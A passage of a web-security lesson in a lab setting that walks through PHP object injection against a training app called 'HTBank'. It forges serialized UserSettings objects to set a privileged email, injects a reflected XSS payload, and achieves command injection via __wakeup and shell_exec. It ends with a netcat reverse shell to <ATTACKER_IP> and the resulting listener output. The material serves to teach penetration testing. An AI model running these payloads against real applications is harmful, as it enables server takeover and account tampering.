+        <span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'export'</span>])) {
+            <span class="hljs-variable">$user</span> = <span class="hljs-title class_">Auth</span>::<span class="hljs-title function_ invoke__">user</span>();
+            <span class="hljs-variable">$userSettings</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">UserSettings</span>(<span class="hljs-variable">$user</span>-&gt;name, <span class="hljs-variable">$user</span>-&gt;email, <span class="hljs-variable">$user</span>-&gt;password, <span class="hljs-variable">$user</span>-&gt;profile_pic);
+            <span class="hljs-variable">$exportedSettings</span> = <span class="hljs-title function_ invoke__">base64_encode</span>(<span class="hljs-title function_ invoke__">serialize</span>(<span class="hljs-variable">$userSettings</span>));
+
+            <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">flash</span>(<span class="hljs-string">'ie-message'</span>, <span class="hljs-string">'Exported user settings!'</span>);
+            <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">flash</span>(<span class="hljs-string">'ie-exported-settings'</span>, <span class="hljs-variable">$exportedSettings</span>);
+        } 
+        <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'import'</span>]) &amp;&amp; !<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'settings'</span>])) {
+            <span class="hljs-variable">$userSettings</span> = <span class="hljs-title function_ invoke__">unserialize</span>(<span class="hljs-title function_ invoke__">base64_decode</span>(<span class="hljs-variable">$request</span>[<span class="hljs-string">'settings'</span>]));
+            <span class="hljs-variable">$user</span> = <span class="hljs-title class_">Auth</span>::<span class="hljs-title function_ invoke__">user</span>();
+            <span class="hljs-variable">$user</span>-&gt;name = <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>();
+            <span class="hljs-variable">$user</span>-&gt;email = <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getEmail</span>();
+            <span class="hljs-variable">$user</span>-&gt;password = <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getPassword</span>();
+            <span class="hljs-variable">$user</span>-&gt;profile_pic = <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getProfilePic</span>();
+            <span class="hljs-variable">$user</span>-&gt;<span class="hljs-title function_ invoke__">save</span>();
+                
+            <span class="hljs-title class_">Session</span>::<span class="hljs-title function_ invoke__">flash</span>(<span class="hljs-string">'ie-message'</span>, <span class="hljs-string">"Imported settings for '"</span> . <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>() . <span class="hljs-string">"'"</span>);
+        }
+        <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">back</span>();
+    }
+    <span class="hljs-keyword">return</span> <span class="hljs-title function_ invoke__">redirect</span>(<span class="hljs-string">"/login"</span>)-&gt;<span class="hljs-title function_ invoke__">withSuccess</span>(<span class="hljs-string">'You must be logged in to complete this action'</span>);
+}
+...
+</code></pre></div><p>Seeing the use of <code>serialize</code> and <code>unserialize</code> confirms that the Base64 string was a serialized PHP object. In this case, the server accepts a serialized <code>UserSettings</code> object (which is defined in <code>app/Helpers/UserSettings.php</code>) and then updates the logged-in user's details according to the deserialized object's values.</p>
+<p>There are no filters or checks on the string when it is imported before it is deserialized, so this looks a lot like something we will be able to exploit.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: Import and export of settings or progress are very popular, especially in games, so always keep an eye out for these features as they may be vulnerable if not properly secured.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Object Injection (PHP)<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-4-h2-1" class="anchored">Updating our Email Address</h2>
+<p>In the previous section we identified calls to <code>serialize</code> and <code>unserialize</code> in <code>handleSettingsIE()</code> which looked very interesting. Looking at <code>app/Helpers/UserSettings.php</code> we can see that <code>Name</code>, <code>Email</code>, <code>Password</code>, and <code>ProfilePic</code> are the details that are stored in this object.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+
+<span class="hljs-keyword">namespace</span> <span class="hljs-title class_">App</span>\<span class="hljs-title class_">Helpers</span>;
+
+<span class="hljs-class"><span class="hljs-keyword">class</span> <span class="hljs-title">UserSettings</span> </span>{
+    <span class="hljs-keyword">private</span> <span class="hljs-variable">$Name</span>;
+    <span class="hljs-keyword">private</span> <span class="hljs-variable">$Email</span>;
+    <span class="hljs-keyword">private</span> <span class="hljs-variable">$Password</span>;
+    <span class="hljs-keyword">private</span> <span class="hljs-variable">$ProfilePic</span>;
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">getName</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">$this</span>-&gt;Name;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">getEmail</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">$this</span>-&gt;Email;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">getPassword</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">$this</span>-&gt;Password;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">getProfilePic</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">return</span> <span class="hljs-variable language_">$this</span>-&gt;ProfilePic;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">setName</span>(<span class="hljs-params"><span class="hljs-variable">$Name</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;Name = <span class="hljs-variable">$Name</span>;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">setEmail</span>(<span class="hljs-params"><span class="hljs-variable">$Email</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;Email = <span class="hljs-variable">$Email</span>;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">setPassword</span>(<span class="hljs-params"><span class="hljs-variable">$Password</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;Password = <span class="hljs-variable">$Password</span>;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">setProfilePic</span>(<span class="hljs-params"><span class="hljs-variable">$ProfilePic</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;ProfilePic = <span class="hljs-variable">$ProfilePic</span>;
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__construct</span>(<span class="hljs-params"><span class="hljs-variable">$Name</span>, <span class="hljs-variable">$Email</span>, <span class="hljs-variable">$Password</span>, <span class="hljs-variable">$ProfilePic</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setName</span>(<span class="hljs-variable">$Name</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setEmail</span>(<span class="hljs-variable">$Email</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setPassword</span>(<span class="hljs-variable">$Password</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setProfilePic</span>(<span class="hljs-variable">$ProfilePic</span>);
+    }
+...
+</code></pre></div><p>With this knowledge, we should be able to generate serialized <code>UserSettings</code> objects with arbitrary details, and since <code>HTBank GmbH</code> told us specifically that you can't create user accounts with <code>@htbank.com</code> email addresses, this is the first thing we will try to do.</p>
+<p>First, we will create a file called <code>UserSettings.php</code> and copy the contents of <code>app/Helpers/UserSettings.php</code> into this. Next, we will create another file named <code>exploit.php</code> in the same directory with the following contents to generate a serialized <code>UserSettings</code> object with the email address <code>attacker@htbank.com</code> and password <code>pentest</code>.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">include</span>(<span class="hljs-string">'UserSettings.php'</span>);
+
+<span class="hljs-keyword">echo</span> <span class="hljs-title function_ invoke__">base64_encode</span>(<span class="hljs-title function_ invoke__">serialize</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">\App\Helpers\UserSettings</span>(<span class="hljs-string">'pentest'</span>, <span class="hljs-string">'attacker@htbank.com'</span>, <span class="hljs-string">'$2y$10$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0.5zuPr3hqk9wfda'</span>, <span class="hljs-string">'default.jpg'</span>)));
+</code></pre></div><p>We can run this PHP file locally and get our serialized object:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php exploit.php 
+
+TzoyNDoiQXBwXEhlbHBlcnNcVXNlclNldHRp...SNIP...WMiO3M6MTE6ImRlZmF1bHQuanBnIjt9
+</code></pre></div><h4>Testing Locally</h4>
+<p>Before we run any attacks against the real target, since we have the source code, it's a good idea to test the attack <code>locally</code> first to double-check that everything works as expected.</p>
+<p>To avoid having to install many dependencies and set up a MySQL server, we will isolate the targeted functionality we need to test. In this case our target function is <code>app/Http/Controllers/HTController.php:handleSettingsIE()</code>, where <code>unserialize</code> is called.</p>
+<p>We can create a file locally called <code>target.php</code> and put the (slightly modified) contents of <code>handleSettingsIE()</code> in, specifically :</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+
+<span class="hljs-keyword">include</span>(<span class="hljs-string">'UserSettings.php'</span>);
+
+<span class="hljs-comment">// else if (isset($request['import']) &amp;&amp; !empty($request['settings'])) {</span>
+<span class="hljs-comment">//   $userSettings = unserialize(base64_decode($request['settings']));</span>
+<span class="hljs-variable">$userSettings</span> = <span class="hljs-title function_ invoke__">unserialize</span>(<span class="hljs-title function_ invoke__">base64_decode</span>(<span class="hljs-variable">$argv</span>[<span class="hljs-number">1</span>]));
+
+<span class="hljs-comment">//   $user = Auth::user();</span>
+<span class="hljs-comment">//   $user-&gt;name = $userSettings-&gt;getName();</span>
+<span class="hljs-comment">//   $user-&gt;email = $userSettings-&gt;getEmail();</span>
+<span class="hljs-comment">//   $user-&gt;password = $userSettings-&gt;getPassword();</span>
+<span class="hljs-comment">//   $user-&gt;profile_pic = $userSettings-&gt;getProfilePic();</span>
+<span class="hljs-comment">//   $user-&gt;save();    </span>
+<span class="hljs-keyword">print</span>(<span class="hljs-string">"\n"</span>);
+<span class="hljs-keyword">print</span>(<span class="hljs-string">'$user-&gt;name = '</span> . <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>() . <span class="hljs-string">"\n"</span>);
+<span class="hljs-keyword">print</span>(<span class="hljs-string">'$user-&gt;email = '</span> . <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getEmail</span>() . <span class="hljs-string">"\n"</span>);
+<span class="hljs-keyword">print</span>(<span class="hljs-string">'$user-&gt;password = '</span> . <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getPassword</span>() . <span class="hljs-string">"\n"</span>);
+<span class="hljs-keyword">print</span>(<span class="hljs-string">'$user-&gt;profile_pic = '</span> . <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getProfilePic</span>() . <span class="hljs-string">"\n"</span>);
+<span class="hljs-keyword">print</span>(<span class="hljs-string">"\n"</span>);
+
+<span class="hljs-comment">//   Session::flash('ie-message', "Imported settings for '" . $userSettings-&gt;getName() . "'");</span>
+<span class="hljs-keyword">print</span>(<span class="hljs-string">'ie-message =&gt; Imported settings for \''</span> . <span class="hljs-variable">$userSettings</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>() . <span class="hljs-string">'\''</span>);
+
+<span class="hljs-comment">// }</span>
+</code></pre></div><p>Now we should be able to test the exploit locally before running it against the live target. Passing the base64-encoded payload we generated as the argument to <code>target.php</code> we can see the values that the application would work with after unserializing:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php target.php TzoyNDoiQXBwXEhlbHBlcnNcVXNlclNldHRp...SNIP...WMiO3M6MTE6ImRlZmF1bHQuanBnIjt9
+<span class="hljs-meta prompt_">
+$</span><span class="language-bash">user-&gt;name = pentest</span>
+<span class="hljs-meta prompt_">$</span><span class="language-bash">user-&gt;email = attacker@htbank.com</span>
+<span class="hljs-meta prompt_">$</span><span class="language-bash">user-&gt;password = $2y$10<span class="hljs-variable">$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0</span>.5zuPr3hqk9wfda</span>
+<span class="hljs-meta prompt_">$</span><span class="language-bash">user-&gt;profile_pic = default.jpg</span>
+
+ie-message =&gt; Imported settings for 'pentest'
+</code></pre></div><p>Everything looks good, so we can continue to re-run the attack against the live target.</p>
+<h4>Running against the Target</h4>
+<p>Pasting the Base64 string into <code>Settings</code> and hitting <code>Import Settings</code>, we get a confirmation message that the settings were imported, and looking at the <code>Update Settings</code> section, we can confirm that our email was updated to <code>attacker@htbank.com</code>. At this point, we can check the other pages if anything is different.</p>
+<p><img class="md-image" src="../../assets/media/8b/8b38bebaa9b0b3dd.webp" alt="Settings page with 'Update Settings' form for username 'pentest', email 'attacker@htbank.coml', and password. Profile picture upload option. 'Import/Export Settings' section with imported settings for 'pentest'. Buttons for 'Update', 'Import Settings', and 'Export Settings'." width="1324" height="662" loading="lazy" decoding="async" data-full="../../assets/media/8b/8b38bebaa9b0b3dd.webp" data-caption="Settings page with 'Update Settings' form for username 'pentest', email 'attacker@htbank.coml', and password. Profile picture upload option. 'Import/Export Settings' section with imported settings for 'pentest'. Buttons for 'Update', 'Import Settings', and 'Export Settings'."></p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Reflected XSS</h2>
+<p>We can see in the screenshot above that our username is displayed in the message after successfully importing a user. Using <code>grep</code> again, we can see that this message is generated in <code>app/Http/Controllers/HTController.php</code> and assigned to the <code>ie-message</code> variable:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep -nr "Imported settings for '" .
+
+./app/Http/Controllers/HTController.php:135: Session::flash('ie-message', "Imported settings for '" . $userSettings-&gt;getName() . "'");
+</code></pre></div><p>Searching for the variable name <code>ie-message</code>, we see a few responses, but one sticks out:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep -nr 'ie-message' .
+...
+./resources/views/settings.blade.php:53: &lt;p class="text-success"&gt;{!! Session::get('ie-message') !!}&lt;/p&gt;
+...
+</code></pre></div><p>Laravel uses the <a href="https://laravel.com/docs/9.x/blade" target="_blank" rel="noopener noreferrer">Blade templating engine</a> for rendering its pages, and usually, when we are displaying variables in templates, we enclose them with <code>{{ ... }}</code>. We can check the <a href="https://laravel.com/docs/9.x/blade#displaying-unescaped-data" target="_blank" rel="noopener noreferrer">documentation</a> and see that enclosing a variable in <code>{!! ... !!}</code> means it will not be run through <code>htmlspecialchars</code> before being displayed.</p>
+<p>User-controlled data, which is displayed back to us without being escaped, is a perfect scenario for XSS, so we can update our <code>exploit.php</code> file to verify this vulnerability by setting the <code>Name</code> field to <code>&lt;script&gt;alert(1)&lt;/script&gt;</code>:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">echo</span> <span class="hljs-title function_ invoke__">base64_encode</span>(<span class="hljs-title function_ invoke__">serialize</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">\App\Helpers\UserSettings</span>(<span class="hljs-string">'&lt;script&gt;alert(1)&lt;/script&gt;'</span>, <span class="hljs-string">'attacker@htbank.com'</span>, <span class="hljs-string">'$2y$10$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0.5zuPr3hqk9wfda'</span>, <span class="hljs-string">'default.jpg'</span>)));
+</code></pre></div><p>Running <code>exploit.php</code> again, we get another Base64-encoded payload:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php exploit.php 
+
+TzoyNDoiQXBwXEhlbHBlcnNcVXNlclNld...SNIP...x0LmpwZyI7fQ==
+</code></pre></div><p>Local testing confirms the payload works as expected:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php target.php 
+
+TzoyNDoiQXBwXEhlbHBlcnNcVXNlclNld...SNIP...x0LmpwZyI7fQ==
+<span class="hljs-meta prompt_">
+$</span><span class="language-bash">user-&gt;name = &lt;script&gt;alert(1)&lt;/script&gt;</span>
+<span class="hljs-meta prompt_">$</span><span class="language-bash">user-&gt;email = attacker@htbank.com</span>
+<span class="hljs-meta prompt_">$</span><span class="language-bash">user-&gt;password = $2y$10<span class="hljs-variable">$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0</span>.5zuPr3hqk9wfda</span>
+<span class="hljs-meta prompt_">$</span><span class="language-bash">user-&gt;profile_pic = default.jpg</span>
+
+ie-message =&gt; Imported settings for '&lt;script&gt;alert(1)&lt;/script&gt;'
+</code></pre></div><p>We can take this payload, and when we import it into the system, we should get a pop-up window signifying a successful <code>reflected XSS</code> attack.</p>
+<p><img class="md-image" src="../../assets/media/9f/9f46828d84112118.webp" alt="HTBank settings page with 'Update Settings' form showing script injection in username field. Alert box from 127.0.0.1:8000 displaying '1'. Buttons for 'OK', settings, and logout. Contact details include hotline and support email." width="1318" height="620" loading="lazy" decoding="async" data-full="../../assets/media/9f/9f46828d84112118.webp" data-caption="HTBank settings page with 'Update Settings' form showing script injection in username field. Alert box from 127.0.0.1:8000 displaying '1'. Buttons for 'OK', settings, and logout. Contact details include hotline and support email."></p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>RCE: Magic Methods<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-5-h2-1" class="anchored">Magic Methods</h2>
+<p>In the previous section, we identified that we could give ourselves an <code>@htbank.com</code> email address and found an XSS vulnerability. As the last step, we will try to get remote code execution on the server.</p>
+<p>Taking another look at <code>app/Helpers/UserSettings.php</code> we can see definitions for the functions <code>__construct</code>, <code>__wakeup()</code> and <code>__sleep()</code> at the bottom of the file:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__construct</span>(<span class="hljs-params"><span class="hljs-variable">$Name</span>, <span class="hljs-variable">$Email</span>, <span class="hljs-variable">$Password</span>, <span class="hljs-variable">$ProfilePic</span></span>) </span>{
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setName</span>(<span class="hljs-variable">$Name</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setEmail</span>(<span class="hljs-variable">$Email</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setPassword</span>(<span class="hljs-variable">$Password</span>);
+        <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">setProfilePic</span>(<span class="hljs-variable">$ProfilePic</span>);
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__wakeup</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-title function_ invoke__">shell_exec</span>(<span class="hljs-string">'echo "$(date +\'[%d.%m.%Y %H:%M:%S]\') Imported settings for user \''</span> . <span class="hljs-variable">$this</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>() . <span class="hljs-string">'\'" &gt;&gt; /tmp/htbank.log'</span>);
+    }
+
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__sleep</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">return</span> <span class="hljs-keyword">array</span>(<span class="hljs-string">"Name"</span>, <span class="hljs-string">"Email"</span>, <span class="hljs-string">"Password"</span>, <span class="hljs-string">"ProfilePic"</span>);
+    }
+}
+</code></pre></div><p>In PHP, functions whose names start with <code>__</code> are reserved for the language. A subset of these functions are so-called <a href="https://www.php.net/manual/en/language.oop5.magic.php" target="_blank" rel="noopener noreferrer">magic methods</a> which include functions like <code>__sleep</code>, <code>__wakeup</code>, <code>__construct</code> and <code>__destruct</code>. These are special methods that overwrite default PHP actions when invoked on an object.</p>
+<p>In total, PHP has 17 <code>magic methods</code>. Ranked based on their <a href="https://www.exakat.io/en/most-popular-php-magic-methods/" target="_blank" rel="noopener noreferrer">usage</a> in open-source projects, they are the following:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Method</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>__construct</td>
+<td>Define a constructor for a class. Called when a new instance is created. E.g. <code>new Class()</code></td>
+</tr>
+<tr>
+<td>__toString</td>
+<td>Define how an object reacts when treated as a string. E.g. <code>echo $obj</code></td>
+</tr>
+<tr>
+<td>__call</td>
+<td>Called when you try to call inaccessible methods in an <strong>object</strong> context E.g. <code>$obj-&gt;doesntExist()</code></td>
+</tr>
+<tr>
+<td>__get</td>
+<td>Called when you try to read inaccessible properties E.g. <code>$obj-&gt;doesntExist</code></td>
+</tr>
+<tr>
+<td>__set</td>
+<td>Called when you try to write inaccessible properties E.g.  <code>$obj-&gt;doesntExist = 1</code></td>
+</tr>
+<tr>
+<td>__clone</td>
+<td>Called when you try to clone an object E.g. <code>$copy = clone $object</code></td>
+</tr>
+<tr>
+<td>__destruct</td>
+<td>Called when an object is destroyed (Opposite of constructor)</td>
+</tr>
+<tr>
+<td>__isset</td>
+<td>Called when you try to call <code>isset()</code> or <code>isempty()</code> on inaccessible properties E.g. <code>isset($obj-&gt;doesntExist)</code></td>
+</tr>
+<tr>
+<td>__invoke</td>
+<td>Called when you try to invoke an object as a function, e.g. <code>$obj()</code></td>
+</tr>
+<tr>
+<td>__sleep</td>
+<td>Called when serializing an object. If __serialize and __sleep are defined, the latter is ignored. E.g. <code>serialize($obj)</code></td>
+</tr>
+<tr>
+<td>__wakeup</td>
+<td>Called when deserializing an object. If __unserialize and __wakeup are defined, the latter is ignored. E.g. <code>unserialize($ser_obj)</code></td>
+</tr>
+<tr>
+<td>__unset</td>
+<td>Called when you try to unset inaccessible properties E.g. <code>unset($obj-&gt;doesntExist)</code></td>
+</tr>
+<tr>
+<td>__callStatic</td>
+<td>Called when you try to call inaccessible methods in a <strong>static</strong> context E.g.  <code>Class::doesntExist()</code></td>
+</tr>
+<tr>
+<td>__set_state</td>
+<td>Called when <code>var_export</code> is called on an object E.g. <code>var_export($obj, true)</code></td>
+</tr>
+<tr>
+<td>__debuginfo</td>
+<td>Called when <code>var_dump</code> is called on an object E.g. <code>var_dump($obj)</code></td>
+</tr>
+<tr>
+<td>__unserialize</td>
+<td>Called when deserializing an object. If __unserialize and __wakeup are defined, __unserialize is used. Only in PHP 7.4+. E.g.  <code>unserialize($obj)</code></td>
+</tr>
+<tr>
+<td>__serialize</td>
+<td>Called when serializing an object. If __serialize and __sleep are defined, __serialize is used. Only in PHP 7.4+. E.g.  <code>unserialize($obj)</code></td>
+</tr>
+</tbody>
+</table></div><p>In our example, <code>__construct</code> overrides the default PHP constructor, allowing us to specify what should happen when a new <code>UserSettings</code> object is created (in this case assigning values from the constructor's parameters). Defining <code>__sleep</code> for the <code>UserSettings</code> object means that whenever the object is <code>serialized</code> this function will be executed prior. Similarly, <code>__wakeup</code> is called right before the object is <code>deserialized</code>.</p>
+<p>Knowing what these methods are, <code>__wakeup</code> sticks out to us. We can see that the function is appending a line to <code>/tmp/htbank.log</code> every time a user is <code>deserialized</code>, which should be each time user settings are imported into the website. What especially stands out here is the use of <code>shell_exec</code> with a variable that we control (<code>$this-&gt;getName()</code> returns the <code>Name</code> property, which we can set).</p>
+<p>Seeing that we can control part of the command that is passed to <code>shell_exec</code>, without any filters, this is an example of a simple command injection. If we set our name to begin with <code>";</code> we can break out of the <code>echo</code> command and run whatever other command we want.</p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Getting a Reverse Shell</h2>
+<p>Knowing that a command injection should be possible, we can update <code>exploit.php</code> to set our name to <code>"; nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/bash; #</code></p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">echo</span> <span class="hljs-title function_ invoke__">base64_encode</span>(<span class="hljs-title function_ invoke__">serialize</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">\App\Helpers\UserSettings</span>(<span class="hljs-string">'"; nc -nv &lt;ATTACKER_IP&gt; 9999 -e /bin/bash;#'</span>, <span class="hljs-string">'attacker@htbank.com'</span>, <span class="hljs-string">'$2y$10$u5o6u2EbjOmobQjVtu87QO8ZwQsDd2zzoqjwS0.5zuPr3hqk9wfda'</span>, <span class="hljs-string">'default.jpg'</span>)));
+...
+</code></pre></div><p>We will run <code>exploit.php</code> again to get our new payload:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php exploit.php 
+TzoyNDoiQXBwXEhlbHBlcnNcVXNlclNldHRp...SNIP...d2ZkYSI7fQ==
+</code></pre></div><p>We can update our local <code>UserSettings.php</code> to print out the entire command that will be passed to <code>shell_exec</code>, just to check if everything is good.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+    <span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">__wakeup</span>(<span class="hljs-params"></span>) </span>{
+        <span class="hljs-keyword">print</span>(<span class="hljs-string">'echo "$(date +\'[%d.%m.%Y %H:%M:%S]\') Imported settings for user \''</span> . <span class="hljs-variable language_">$this</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>() . <span class="hljs-string">'\'" &gt;&gt; /tmp/htbank.log'</span>);
+        <span class="hljs-title function_ invoke__">shell_exec</span>(<span class="hljs-string">'echo "$(date +\'[%d.%m.%Y %H:%M:%S]\') Imported settings for user \''</span> . <span class="hljs-variable">$this</span>-&gt;<span class="hljs-title function_ invoke__">getName</span>() . <span class="hljs-string">'\'" &gt;&gt; /tmp/htbank.log'</span>);
+    }
+...
+</code></pre></div><h4>Testing Locally</h4>
+<p>First, we should start a local Netcat listener and test the payload locally.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php target.php 
+
+TzoyNDoiQXBwXEhlbHBlcnNcVXNlclNldHRp...SNIP...d2ZkYSI7fQ==
+echo "$(date +'[%d.%m.%Y %H:%M:%S]') Imported settings for user '"; nc -nv 127.0.0.1 9999 -e /bin/bash;#'" &gt;&gt; /tmp/htbank.logNcat: Version 7.93 ( https://nmap.org/ncat )
+Ncat: Connected to 127.0.0.1:9999.
+</code></pre></div><p>We can see that the command injection was successful, and you may notice that none of the values were printed out like the other times we ran <code>target.php</code> (until we close Netcat).</p>
+<h4>Running against the Target</h4>
+<p>We can restart the listener on our attacking machine and once we import the payload into the web application we should get a reverse shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+
+Ncat: Version 7.92 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 172.20.0.4.
+Ncat: Connection from 172.20.0.4:43134.
+ls -l
+total 12
+drwxr-xr-x 2 sammy sammy 4096 Oct  8 22:47 css
+-rw-r--r-- 1 sammy sammy    0 Sep 20 13:19 favicon.ico
+-rw-r--r-- 1 sammy sammy 1710 Sep 20 13:19 index.php
+-rw-r--r-- 1 sammy sammy   24 Sep 20 13:19 robots.txt
+</code></pre></div><hr>
+<h2 id="section-5-h2-3" class="anchored">Other Attacks</h2>
